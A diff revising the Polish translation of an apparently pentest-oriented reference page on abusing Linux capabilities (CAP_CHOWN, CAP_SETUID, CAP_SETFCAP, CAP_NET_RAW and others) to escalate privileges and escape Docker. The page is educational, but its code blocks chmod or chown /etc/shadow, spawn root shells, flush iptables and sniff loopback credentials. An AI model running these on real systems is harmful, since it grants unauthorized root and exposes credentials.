-Aby **uciec** z kontenera Docker, możesz **pobrać** z hosta pliki `/etc/shadow` i `/etc/passwd`, **dodać** do nich **nowego użytkownika**, a następnie użyć **`shocker_write`**, aby je nadpisać. Następnie **uzyskaj dostęp** przez **ssh**.
+Aby wydostać się z kontenera Dockera, możesz **pobrać** z hosta pliki `/etc/shadow` i `/etc/passwd`, **dodać** do nich **nowego użytkownika**, a następnie użyć **`shocker_write`** , aby je nadpisać. Potem **zalogować się** przez **ssh**.
 
-**Kod tej techniki skopiowano z laboratorium „Abusing DAC_OVERRIDE Capability” na stronie** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
+**Kod tej techniki skopiowano z laboratorium „Nadużywanie uprawnienia DAC_OVERRIDE” z** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
 ## CAP_CHOWN
 
-**Ta capability pozwala procesowi zmieniać właściciela plików**.<sup>[[14]](#references)</sup>
+**To uprawnienie pozwala procesowi zmieniać właścicieli plików**.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-Załóżmy, że plik binarny **`python`** ma tę capability; możesz zmienić właściciela pliku takiego jak **`shadow`**, a następnie wykorzystać uzyskany dostęp do jego modyfikacji, jeśli pozwalają na to pozostałe uprawnienia:
+Załóżmy, że plik binarny **`python`** ma to uprawnienie; możesz zmienić właściciela pliku, takiego jak **`shadow`**, a następnie wykorzystać uzyskany dostęp, aby go zmodyfikować, jeśli pozwalają na to inne uprawnienia:
 
 ```bash
 python -c 'import os;os.chown("/etc/shadow",1000,1000)'
 ```
 
-Lub gdy plik binarny **`ruby`** ma to uprawnienie:
+Albo użyć pliku binarnego **`ruby`** z tym uprawnieniem:
 
 ```bash
 ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
@@ -1204,11 +1204,11 @@ ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
 
 ## CAP_FOWNER
 
-**Ta capability omija kontrole własności przy wielu operacjach na plikach, w tym przy zmianie uprawnień**.<sup>[[14]](#references)</sup>
+**To uprawnienie omija kontrolę właściciela przy wielu operacjach na plikach, w tym przy zmianie uprawnień**.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-Jeśli python ma tę capability, możesz zmienić uprawnienia pliku shadow, **zmienić hasło roota** i eskalować uprawnienia:
+Jeśli Python ma to uprawnienie, możesz zmienić uprawnienia pliku shadow, **zmienić hasło roota** i eskalować uprawnienia:
 
 ```bash
 python -c 'import os; os.chmod("/etc/shadow", 0o666)'
@@ -1216,11 +1216,11 @@ python -c 'import os; os.chmod("/etc/shadow", 0o666)'
 
 ### CAP_SETUID
 
-**To uprawnienie pozwala procesowi zmienić efektywny identyfikator użytkownika, z uwzględnieniem reguł dotyczących poświadczeń i uprawnień egzekwowanych przez jądro**.<sup>[[14]](#references)</sup>
+**To uprawnienie pozwala procesowi zmienić efektywny identyfikator użytkownika, z zastrzeżeniem reguł dotyczących poświadczeń i uprawnień egzekwowanych przez jądro**.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-Jeśli python ma to **uprawnienie**, możesz bardzo łatwo go nadużyć, aby eskalować uprawnienia do roota:
+Jeśli Python ma to **uprawnienie**, możesz łatwo je wykorzystać do eskalacji uprawnień do roota:
 
 ```python
 import os
@@ -1239,17 +1239,17 @@ os.setuid(0)
 os.system("/bin/bash")
 ```
 
-W przypadku **niestandardowego** pliku wykonywalnego z efektywnym `CAP_SETUID` sprawdź osiągalną ścieżkę kodu, zamiast zakładać, że sama capability zapewnia dostęp do powłoki. Tekst kontrolowany przez wywołującego, przekazany jako *format string* do [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html), może ujawnić lub zmienić pamięć procesu; użyteczna zmiana uprawnień nadal wymaga podatnego wywołania, kontrolowanego wejścia oraz późniejszego działania po `setuid(0)`. Jeśli to działanie uruchamia zewnętrzny program pomocniczy po nazwie, sprawdź efektywną tożsamość w chwili uruchomienia, faktyczną wartość `PATH` oraz to, czy wcześniejszy przeszukiwany katalog jest zapisywalny i dostępny dla wywołującego. Nieefektywna file capability, `no_new_privs`, stała zaufana ścieżka do programu pomocniczego albo nieosiągalna gałąź zmieniają wynik. Przeanalizuj plik binarny lub dostępny kod źródłowy offline; podczas rutynowego rozpoznania nie uruchamiaj podejrzanego programu pomocniczego z podwyższonymi uprawnieniami.
+W przypadku **własnego** pliku wykonywalnego z efektywnym `CAP_SETUID` sprawdź osiągalną ścieżkę wykonania kodu, zamiast zakładać, że samo uprawnienie zapewnia powłokę. Tekst kontrolowany przez wywołującego, przekazany jako *łańcuch formatu* do [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html), może ujawnić lub zmienić pamięć procesu; użyteczna zmiana uprawnień nadal zależy od podatnego wywołania, kontrolowanego wejścia i późniejszego działania po `setuid(0)`. Jeśli to działanie uruchamia zewnętrzny program pomocniczy na podstawie nazwy, sprawdź efektywną tożsamość w chwili jego uruchomienia, rzeczywistą wartość `PATH` oraz to, czy wcześniejszy katalog przeszukiwany w tej ścieżce jest zapisywalny i dostępny dla wywołującego. Nieefektywne uprawnienie pliku, `no_new_privs`, stała ścieżka do zaufanego programu pomocniczego lub nieosiągalna gałąź zmieniają wynik. Przeanalizuj plik binarny lub dostępny kod źródłowy w trybie offline; podczas rutynowego rozpoznania nie uruchamiaj podejrzanego programu pomocniczego z podwyższonymi uprawnieniami.
 
 ## CAP_SETGID
 
-**Ta capability pozwala procesowi zmienić efektywny identyfikator grupy, z uwzględnieniem reguł dotyczących poświadczeń i capabilities egzekwowanych przez kernel**.<sup>[[14]](#references)</sup>
+**To uprawnienie pozwala procesowi zmienić efektywny identyfikator grupy, z zastrzeżeniem reguł dotyczących poświadczeń i uprawnień egzekwowanych przez jądro**.<sup>[[14]](#references)</sup>
 
-Istnieje wiele plików, które możesz **nadpisać, aby eskalować uprawnienia**; [**tutaj znajdziesz pomysły**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges).
+Istnieje wiele plików, które możesz **nadpisać, aby eskalować uprawnienia** ; [**tutaj znajdziesz kilka pomysłów**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges).
 
 **Przykład z plikiem binarnym**
 
-W takim przypadku należy poszukać interesujących plików, które grupa może odczytać, ponieważ możesz podszyć się pod dowolną grupę:
+W tym przypadku poszukaj interesujących plików, które grupa może odczytać, ponieważ możesz podszyć się pod dowolną grupę:
 
 ```bash
 #Find every file writable by a group
@@ -1260,7 +1260,7 @@ find /etc -maxdepth 1 -perm /g=w -exec ls -lLd {} \; 2>/dev/null
 find /etc -maxdepth 1 -perm /g=r -exec ls -lLd {} \; 2>/dev/null
 ```
 
-Gdy znajdziesz plik, którego odczyt lub zapis możesz wykorzystać do eskalacji uprawnień, możesz **uruchomić shell z uprawnieniami interesującej cię grupy** za pomocą:
+Gdy znajdziesz plik, którego odczyt lub zapis możesz wykorzystać do eskalacji uprawnień, możesz **uzyskać powłokę, podszywając się pod interesującą grupę** za pomocą:
 
 ```python
 import os
@@ -1268,19 +1268,19 @@ os.setgid(42)
 os.system("/bin/bash")
 ```
 
-W tym przypadku podszyto się pod grupę shadow, dzięki czemu można odczytać plik `/etc/shadow`:
+W tym przypadku podszyto się pod grupę shadow, dzięki czemu możesz odczytać plik `/etc/shadow`:
 
 ```bash
 cat /etc/shadow
 ```
 
-### Połączony łańcuch: CAP_SETGID + CAP_CHOWN
+### <span class="translation-source-anchor" id="combined-chain-cap_setgid--cap_chown"></span>Połączony łańcuch: CAP_SETGID + CAP_CHOWN
 
-Gdy obie capabilities są dostępne w tym samym helperze, praktyczny łańcuch wygląda następująco:
+Gdy obie możliwości są dostępne w tym samym programie pomocniczym, praktyczny łańcuch wygląda następująco:
 
 1. Zmień EGID na `shadow` (lub inną uprzywilejowaną grupę).
-2. Użyj `chown` na `/etc/shadow`, aby ustawić swój UID, pozostawiając grupę `shadow`.
-3. Odczytaj docelowy hash i złam go lub wykonaj pivot.
+2. Użyj `chown` na pliku `/etc/shadow`, aby ustawić swój UID, zachowując grupę `shadow`.
+3. Odczytaj hash celu i złam go lub wykorzystaj do dalszego dostępu.
 
 ```python
 import os
@@ -1294,17 +1294,17 @@ os.chown("/etc/shadow", LAB_UID, SHADOW_GID)
 os.system("grep '^root:' /etc/shadow > /tmp/root.hash")
 ```
 
-Pozwala to uniknąć bezpośredniego uzyskiwania pełnych uprawnień root i często wystarcza do pivotowania przez ponowne użycie poświadczeń.
+Dzięki temu nie trzeba bezpośrednio uzyskiwać pełnych uprawnień roota, a często wystarcza to, by uzyskać dalszy dostęp przez ponowne użycie poświadczeń.
 
-Jeśli zainstalowany jest **docker**, możesz **podszyć się** pod grupę **docker** i nadużyć jej, aby komunikować się z [**docker socket** i eskalować uprawnienia](#writable-docker-socket).
+Jeśli zainstalowano **docker** , możesz **podszyć się pod** **grupę docker** i wykorzystać to, aby komunikować się z [**gniazdem dockera** i eskalować uprawnienia](#writable-docker-socket).
 
 ## CAP_SETFCAP
 
-**Ta capability pozwala procesowi ustawiać capabilities plików**.<sup>[[14]](#references)</sup>
+**Ta możliwość pozwala procesowi ustawiać możliwości plików**.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-Jeśli python ma tę **capability**, możesz bardzo łatwo ją nadużyć, aby eskalować uprawnienia do root:
+Jeśli Python ma tę **możliwość**, możesz bardzo łatwo ją wykorzystać, aby eskalować uprawnienia do roota:
 
 ```python:setcapability.py
 import ctypes, sys
@@ -1334,14 +1334,14 @@ python setcapability.py /usr/bin/python2.7
 ```
 
 > [!WARNING]
-> Nowo zapisany zestaw capabilities pliku zastępuje poprzedni zestaw; jeśli następnie uruchomisz helpera tylko z nowymi capabilities, może on nie zachować `CAP_SETFCAP`, aby zaktualizować inny plik.<sup>[[14]](#references)[[25]](#references)</sup>
+> Nowo zapisany zestaw możliwości pliku zastępuje poprzedni zestaw; jeśli następnie program pomocniczy zostanie uruchomiony tylko z nowymi możliwościami, może już nie zachować `CAP_SETFCAP`, aby zaktualizować inny plik.<sup>[[14]](#references)[[25]](#references)</sup>
 
-Gdy masz już [SETUID capability](linux-capabilities.md#cap_setuid), możesz przejść do tej sekcji, aby sprawdzić, jak eskalować uprawnienia.
+Gdy uzyskasz [możliwość SETUID](linux-capabilities.md#cap_setuid), przejdź do jej sekcji, aby sprawdzić, jak eskalować uprawnienia.
 
-**Przykład ze środowiskiem (Docker breakout)**
+**Przykład ze środowiskiem (ucieczka z Dockera)**
 
-Domyślny zestaw capabilities Docker, zgodnie z dokumentacją, obejmuje **CAP_SETFCAP**, ale rzeczywisty zestaw zależy od konfiguracji runtime’u.<sup>[[19]](#references)</sup>
-Możesz sprawdzić capabilities procesu za pomocą:
+Udokumentowany domyślny zestaw możliwości Dockera obejmuje **CAP_SETFCAP**, ale faktyczny zestaw zależy od konfiguracji środowiska uruchomieniowego.<sup>[[19]](#references)</sup>
+Możesz sprawdzić możliwości procesu za pomocą:
 
 ```bash
 cat /proc/`pidof bash`/status | grep Cap
@@ -1355,7 +1355,7 @@ capsh --decode=00000000a80425fb
 0x00000000a80425fb=cap_chown,cap_dac_override,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_net_bind_service,cap_net_raw,cap_sys_chroot,cap_mknod,cap_audit_write,cap_setfcap
 ```
 
-Ta capability umożliwia zapisywanie capabilities plików, ale sama w sobie nie nadaje ich bieżącemu procesowi ani nie omija reguł dotyczących pliku, bounding setu i przestrzeni nazw, stosowanych podczas wykonywania pliku.<sup>[[14]](#references)</sup>
+Ta możliwość pozwala zapisywać możliwości plików, ale sama w sobie nie nadaje ich bieżącemu procesowi ani nie omija reguł dotyczących plików, zestawu ograniczającego i przestrzeni nazw, które obowiązują podczas uruchamiania pliku.<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/gdb
@@ -1367,15 +1367,15 @@ setcap cap_sys_admin,cap_sys_ptrace+eip /usr/bin/gdb
 bash: /usr/bin/gdb: Operation not permitted
 ```
 
-Dozwolone capabilities pliku są ograniczone przez zbiór ograniczający capabilities procesu, a bit efektywności pliku określa, czy dozwolony zbiór pliku zostanie dodany do zbioru efektywnego procesu. Dlatego dodanie capabilities do pliku nie sprawia automatycznie, że wszystkie żądane capabilities będą możliwe do użycia podczas wykonania.<sup>[[14]](#references)</sup>
+Dozwolone możliwości pliku są ograniczone przez zestaw ograniczający możliwości procesu, a bit efektywności pliku określa, czy dozwolony zestaw pliku zostanie dodany do efektywnego zestawu procesu. Dlatego dodanie możliwości do pliku nie oznacza, że każda żądana możliwość będzie automatycznie dostępna podczas jego uruchamiania.<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_RAWIO
 
-[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia wykonywanie wielu wrażliwych operacji, w tym dostęp do `/dev/mem`, `/dev/kmem` lub `/proc/kcore`, modyfikowanie `mmap_min_addr`, korzystanie z wywołań systemowych `ioperm(2)` i `iopl(2)` oraz wykonywanie różnych poleceń dyskowych. Ta capability umożliwia również użycie `FIBMAP ioctl(2)`, co w [przeszłości](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html) powodowało problemy. Zgodnie ze stroną man pozwala ona także posiadaczowi wykonywać różne operacje specyficzne dla urządzeń na innych urządzeniach.<sup>[[14]](#references)</sup>
+[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia wykonywanie szeregu wrażliwych operacji, w tym dostęp do `/dev/mem`, `/dev/kmem` lub `/proc/kcore`, modyfikowanie `mmap_min_addr`, dostęp do wywołań systemowych `ioperm(2)` i `iopl(2)` oraz wykonywanie różnych poleceń dyskowych. `FIBMAP ioctl(2)` jest również włączony za pośrednictwem tej możliwości, co w [przeszłości](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html) powodowało problemy. Zgodnie ze stroną podręcznika ta możliwość pozwala także jej posiadaczowi wykonywać szereg operacji specyficznych dla urządzeń na innych urządzeniach.<sup>[[14]](#references)</sup>
 
-Może to być przydatne do **privilege escalation** i **Docker breakout**.<sup>[[14]](#references)</sup>
+Może to być przydatne do **eskalacji uprawnień** i **wydostania się z kontenera Docker**.<sup>[[14]](#references)</sup>
 
-Sama capability nie udostępnia użytecznego interfejsu. Do przeprowadzenia container breakout potrzebne są ponadto dostępne urządzenie lub zasób hosta, odpowiednie uprawnienia device-cgroup i systemu plików, a także technika zależna od sprzętu i jądra. Ścisłe ograniczenia `/dev/mem`, kernel lockdown, wirtualizacja, seccomp i polityka LSM często blokują ogólne ścieżki. Najpierw zweryfikuj capability i dostępne zasoby:
+Sama możliwość nie udostępnia użytecznego interfejsu. Do wydostania się z kontenera potrzebny jest dodatkowo dostępny zasób lub urządzenie hosta, odpowiednie uprawnienia device-cgroup i systemu plików, a także technika zależna od sprzętu i jądra. Ścisłe ograniczenia dotyczące `/dev/mem`, blokada jądra, wirtualizacja, seccomp i zasady LSM często eliminują ogólne ścieżki. Najpierw zweryfikuj tę możliwość i zakres jej udostępnienia:
 
 ```bash
 capsh --print | grep cap_sys_rawio
@@ -1383,7 +1383,7 @@ ls -l /dev/mem /dev/port 2>/dev/null
 find /sys/bus/pci/devices -maxdepth 2 -name 'resource*' -ls 2>/dev/null
 ```
 
-Jeśli `/dev/mem` jest zatwierdzonym interfejsem, w odizolowanym laboratorium można zademonstrować ujawnienie pamięci węzła poza granicami przez odczytanie i zahashowanie zakresu wybranego na podstawie mapy sprzętowej tego laboratorium:
+Jeśli `/dev/mem` jest zatwierdzonym interfejsem, w jednorazowym środowisku laboratoryjnym można zademonstrować ujawnienie pamięci węzła poza granicą izolacji, odczytując i haszując zakres wybrany na podstawie mapy sprzętowej tego środowiska:
 
 ```bash
 approved_physical_address=<lab-provided-decimal-address>
@@ -1395,15 +1395,15 @@ sha256sum /tmp/ht-rawio-proof.bin
 rm /tmp/ht-rawio-proof.bin
 ```
 
-Nie zgaduj zakresu: odczyt niektórych regionów MMIO może powodować skutki uboczne, a prawidłowy adres na jednej platformie może sterować sprzętem lub pamięcią jądra na innej. Modyfikowanie pamięci jądra lub sterowanie urządzeniami wymaga zatwierdzonego, specyficznego dla platformy dowodu; nie istnieje bezpieczny, uniwersalny przykład bezpośredniego zapisu.
+Nie zgaduj zakresu: odczyt niektórych obszarów MMIO może powodować skutki uboczne, a prawidłowy adres na jednej platformie może sterować sprzętem lub pamięcią jądra na innej. Modyfikacja pamięci jądra lub sterowanie urządzeniem wymagają zatwierdzonego dowodu dostosowanego do konkretnej platformy; nie istnieje bezpieczny, uniwersalny przykład surowego zapisu.
 
 ## CAP_KILL
 
-**Ta capability omija kontrole uprawnień przy wysyłaniu sygnałów do procesów w przypadkach określonych przez jądro**.<sup>[[14]](#references)</sup>
+**Ta możliwość omija kontrole uprawnień przy wysyłaniu sygnałów do procesów w przypadkach określonych przez jądro**.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-Załóżmy, że plik binarny **`python`** ma tę capability. Jeśli udałoby ci się **również zmodyfikować konfigurację jakiejś usługi lub gniazda** (albo dowolny plik konfiguracyjny powiązany z usługą), mógłbyś umieścić w nim backdoor, a następnie zabić proces powiązany z tą usługą i poczekać, aż nowy plik konfiguracyjny zostanie wykonany z twoim backdoorem.
+Załóżmy, że plik binarny **`python`** ma tę możliwość. Jeśli udałoby Ci się **zmodyfikować także konfigurację jakiejś usługi lub gniazda** (albo dowolny plik konfiguracyjny powiązany z usługą), mógłbyś umieścić w nim backdoor, a następnie zakończyć proces powiązany z tą usługą i poczekać, aż nowy plik konfiguracyjny zostanie uruchomiony z Twoim backdoorem.
 
 ```python
 #Use this python code to kill arbitrary processes
@@ -1413,9 +1413,9 @@ pgid = os.getpgid(341)
 os.killpg(pgid, signal.SIGKILL)
 ```
 
-**Privesc z kill**
+**Eskalacja uprawnień za pomocą kill**
 
-Jeśli masz capabilities kill, a jakiś **program Node działa jako root** (lub jako inny użytkownik), możesz prawdopodobnie **wysłać** mu **sygnał SIGUSR1**, aby **otworzyć debugger Node**, z którym możesz się połączyć.
+Jeśli masz uprawnienia do używania kill, a jakiś **program Node działa jako root** (lub jako inny użytkownik), prawdopodobnie możesz **wysłać** mu **sygnał SIGUSR1** i spowodować **otwarcie debuggera Node** , z którym można się połączyć.
 
 ```bash
 kill -s SIGUSR1 <nodejs-ps>
@@ -1430,11 +1430,11 @@ kill -s SIGUSR1 <nodejs-ps>
 
 ## CAP_NET_BIND_SERVICE
 
-**Ta capability pozwala na nasłuchiwanie na portach internetowych poniżej 1024.** Nie zapewnia bezpośrednio szerszych możliwości eskalacji uprawnień.<sup>[[14]](#references)</sup>
+**Ta możliwość pozwala wiązać się z portami internetowymi o numerach poniżej 1024.** Nie zapewnia bezpośrednio szerszych możliwości eskalacji uprawnień.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
-Jeśli **`python`** ma tę capability, będzie mógł nasłuchiwać na dowolnym porcie, a nawet łączyć się z niego z dowolnym innym portem (niektóre usługi wymagają połączeń z portów uprzywilejowanych)
+Jeśli **`python`** ma tę możliwość, będzie mógł nasłuchiwać na dowolnym porcie, a nawet łączyć się z niego z dowolnym innym portem (niektóre usługi wymagają połączeń z portów o określonych uprawnieniach).
 
 {{#tabs}}
 {{#tab name="Listen"}}
@@ -1466,28 +1466,28 @@ s.connect(('10.10.10.10',500))
 
 ## CAP_NET_RAW
 
-[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) umożliwia procesom **tworzenie gniazd RAW i PACKET**, pozwalając im generować i wysyłać dowolne pakiety sieciowe. Może to prowadzić do zagrożeń bezpieczeństwa w środowiskach kontenerowych, takich jak spoofing pakietów, wstrzykiwanie ruchu i omijanie mechanizmów kontroli dostępu do sieci. Złośliwe osoby mogą wykorzystać tę możliwość do zakłócania routingu kontenerów lub naruszenia bezpieczeństwa sieci hosta, zwłaszcza przy braku odpowiedniej ochrony zapory sieciowej. Ponadto **CAP_NET_RAW** obsługuje takie operacje jak ping za pomocą żądań RAW ICMP.<sup>[[14]](#references)</sup>
+[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) pozwala procesom **tworzyć gniazda RAW i PACKET**, umożliwiając generowanie i wysyłanie dowolnych pakietów sieciowych. Może to prowadzić do zagrożeń bezpieczeństwa w środowiskach kontenerowych, takich jak fałszowanie pakietów, wstrzykiwanie ruchu i omijanie kontroli dostępu do sieci. Złośliwi aktorzy mogą wykorzystać tę możliwość do zakłócania routingu kontenerów lub naruszenia bezpieczeństwa sieci hosta, zwłaszcza przy braku odpowiednich zabezpieczeń zapory sieciowej. Ponadto **CAP_NET_RAW** umożliwia wykonywanie takich operacji jak ping za pomocą żądań ICMP typu RAW.<sup>[[14]](#references)</sup>
 
-**Może to umożliwić przechwytywanie pakietów za pomocą odpowiedniego interfejsu gniazda.** Nie zapewnia bezpośrednio szerszej eskalacji uprawnień.<sup>[[14]](#references)</sup>
+**Może to umożliwić przechwytywanie pakietów za pomocą odpowiedniego interfejsu gniazd.** Nie zapewnia bezpośrednio szerszych możliwości eskalacji uprawnień.<sup>[[14]](#references)</sup>
 
-W przypadku ścieżki prowadzącej do ujawnienia danych uwierzytelniających sprawdź również, czy bieżące konto może uruchomić narzędzie do przechwytywania z efektywnymi capabilities, czy odpowiedni ruch przechodzi przez interfejs widoczny w jego network namespace oraz czy dane uwierzytelniające są przesyłane jawnym tekstem. Na przykład dane uwierzytelniające HTTP Basic przesyłane niezabezpieczonym HTTP mogą być widoczne na loopback, jeśli narzędzie do przechwytywania ma dostęp do tego interfejsu. Przejście na inne konto wymaga ponadto, aby przechwycone dane uwierzytelniające działały dla innej tożsamości; file capability ani widoczne żądanie logowania same w sobie nie dowodzą ponownego użycia hasła.
+Aby potwierdzić możliwość ujawnienia danych uwierzytelniających, sprawdź też, czy bieżące konto może uruchomić narzędzie do przechwytywania z efektywnymi uprawnieniami, czy odpowiedni ruch przechodzi przez interfejs widoczny w jego przestrzeni nazw sieci oraz czy dane uwierzytelniające są przesyłane jawnym tekstem. Na przykład dane uwierzytelniające HTTP Basic przesyłane przez nieszyfrowane HTTP mogą być widoczne na interfejsie loopback, jeśli narzędzie do przechwytywania ma do niego dostęp. Przejście na inne konto wymaga dodatkowo, aby przechwycone dane uwierzytelniające działały dla innej tożsamości; sama możliwość pliku ani widoczne żądanie logowania nie dowodzą ponownego użycia hasła.
 
-Na hoście bezprzewodowym wskazówką wartą sprawdzenia może być również wykonywalne narzędzie do audytu WPS, takie jak `reaver`, z efektywnym `CAP_NET_RAW`, oraz AP i interfejs w trybie monitorowania widoczne przez `iw dev`. **Nie** dowodzi to możliwości skutecznej eskalacji uprawnień: AP musi obsługiwać uwierzytelnianie za pomocą PIN-u WPS bez skutecznej blokady, być osiągalny z interfejsu bezprzewodowego i ujawniać PSK; uprawnienia hosta zmieniają się tylko wtedy, gdy ten PSK jest ponownie używany dla konta. Pasywne rozpoznanie powinno raportować tryby interfejsów i capabilities, a nie wysyłać sond ani próbować PIN-ów. Informacje o podatności PIN-u WPS znajdziesz w [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755), a informacje o działaniu narzędzia w [dokumentacji projektu Reaver](https://github.com/shift/reaver-wps).
+Na hoście bezprzewodowym wykonywalne narzędzie do audytu WPS, takie jak `reaver` z efektywnym uprawnieniem `CAP_NET_RAW`, a także punkt dostępowy i interfejs w trybie monitorowania widoczny przez `iw dev`, to kolejna wskazówka przy przeglądzie. To **nie** dowód na możliwość skutecznej eskalacji uprawnień: punkt dostępowy musi udostępniać uwierzytelnianie PIN-em WPS bez skutecznej blokady, być osiągalny z interfejsu bezprzewodowego i ujawniać klucz PSK; uprawnienia hosta zmienią się tylko wtedy, gdy ten PSK zostanie ponownie użyty dla konta. Pasywna enumeracja powinna raportować tryby i możliwości interfejsów, a nie wysyłać sond ani próbować kodów PIN. Zobacz [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755), aby poznać podatność PIN-u WPS, oraz [dokumentację projektu Reaver](https://github.com/shift/reaver-wps), aby dowiedzieć się, jak działa to narzędzie.
 
 **Przykład z plikiem binarnym**
 
-Jeśli plik binarny **`tcpdump`** ma tę capability, możesz go użyć do przechwytywania informacji o sieci.
+Jeśli plik binarny **`tcpdump`** ma tę możliwość, będzie można użyć go do przechwytywania informacji o sieci.
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/sbin/tcpdump = cap_net_raw+ep
 ```
 
-Jeśli **środowisko** przyznaje tę capability, **`tcpdump`** również może jej użyć do sniffowania ruchu.<sup>[[14]](#references)</sup>
+Jeśli **środowisko** przyzna tę możliwość, **`tcpdump`** może jej również użyć do przechwytywania ruchu.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym 2**
 
-Poniższy przykład to kod **`python2`**, który może się przydać do przechwytywania ruchu z interfejsu „**lo**” (**localhost**). Kod pochodzi z laboratorium „_The Basics: CAP-NET_BIND + NET_RAW_” dostępnego na stronie [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com).<sup>[[1]](#references)</sup>
+Poniższy przykład to kod **`python2`** , który może być przydatny do przechwytywania ruchu z interfejsu „**lo**” (**localhost**). Kod pochodzi z laboratorium „_Podstawy: CAP-NET_BIND + NET_RAW_” z [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
 ```python
 import socket
@@ -1535,13 +1535,13 @@ while True:
 
 ## CAP_NET_ADMIN + CAP_NET_RAW
 
-[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) daje posiadaczowi możliwość **zmieniania konfiguracji sieci**, w tym ustawień zapory sieciowej, tablic routingu, uprawnień gniazd i ustawień interfejsów sieciowych w bieżącej przestrzeni nazw sieci. Może też włączyć tryb promiscuous na interfejsie w tej przestrzeni nazw; może to ujawnić ruch docierający do tego interfejsu, ale samo w sobie nie pozwala na przechwytywanie ruchu z dowolnych interfejsów w innych przestrzeniach nazw sieci.<sup>[[14]](#references)</sup>
+[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) daje posiadaczowi możliwość **zmieniania konfiguracji sieci**, w tym ustawień zapory, tablic routingu, uprawnień gniazd i ustawień interfejsów sieciowych w bieżącej przestrzeni nazw sieci. Może również włączyć tryb promiscuous na interfejsie w tej przestrzeni nazw; może to ujawnić ruch dostarczany do tego interfejsu, ale samo w sobie nie umożliwia podsłuchiwania dowolnych interfejsów w innych przestrzeniach nazw sieci.<sup>[[14]](#references)</sup>
 
-Operacje te dotyczą **bieżącej przestrzeni nazw sieci** procesu. Kontrola stanu sieci hosta wymaga `--network=host`, Kubernetes `hostNetwork: true` lub osobnego mechanizmu wejścia do przestrzeni nazw. Samo `CAP_NET_RAW` nie zapewnia ogólnej powłoki hosta, ale było elementem udokumentowanego, specyficznego dla protokołu sposobu ucieczki: historyczny łańcuch w GCE łączył uprawnienia roota, przestrzeń nazw sieci hosta, `CAP_NET_ADMIN`, `CAP_NET_RAW`, nieszyfrowany ruch metadanych i podatne na wyścig żądanie guest agenta służące do wstrzyknięcia klucza SSH. Pełne wymagania wstępne i współczesne uwagi dotyczące metadanych HTTPS opisano w [GCP - Network Docker Escape](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html).
+Te operacje wpływają na **bieżącą przestrzeń nazw sieci** procesu. Kontrola stanu sieci hosta wymaga `--network=host`, Kubernetes `hostNetwork: true` albo odrębnego mechanizmu wejścia do przestrzeni nazw. Samo `CAP_NET_RAW` nie zapewnia ogólnej powłoki hosta, ale brało udział w udokumentowanym, specyficznym dla protokołu sposobie ucieczki: historyczny łańcuch ataku GCE łączył uprawnienia roota, przestrzeń nazw sieci hosta, `CAP_NET_ADMIN`, `CAP_NET_RAW`, nieszyfrowany ruch metadanych i podatne na wyścig żądanie agenta gościa w celu wstrzyknięcia klucza SSH. Zobacz [GCP — ucieczka z Dockera przez sieć](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html), aby poznać pełne wymagania wstępne i zastrzeżenia dotyczące współczesnych metadanych HTTPS.
 
 **Przykład z plikiem binarnym**
 
-Załóżmy, że **plik binarny python** ma następujące capabilities.
+Załóżmy, że **plik binarny Pythona** ma te możliwości.
 
 ```python
 #Dump iptables filter table rules
@@ -1557,11 +1557,11 @@ iptc.easy.flush_table('filter')
 
 ## CAP_LINUX_IMMUTABLE
 
-**Ta capability pozwala modyfikować flagi inode, takie jak immutable i append-only. Nie zapewnia bezpośrednio szerszych uprawnień do eskalacji uprawnień.**<sup>[[14]](#references)</sup>
+**Ta możliwość pozwala modyfikować flagi i-węzła, takie jak immutable i append-only.** Nie zapewnia bezpośrednio szerszej eskalacji uprawnień.<sup>[[14]](#references)</sup>
 
-**Przykład z użyciem pliku binarnego**
+**Przykład z plikiem binarnym**
 
-Jeśli okaże się, że plik jest immutable, a python ma tę capability, możesz **usunąć atrybut immutable i umożliwić modyfikowanie pliku:**
+Jeśli okaże się, że plik jest niezmienny, a Python ma tę możliwość, możesz **usunąć atrybut immutable i umożliwić modyfikowanie pliku:**
 
 ```python
 #Check that the file is imutable
@@ -1588,10 +1588,10 @@ with open('/path/to/file.sh', 'a') as f:
     f.write('New content for the file\n')
 ```
 
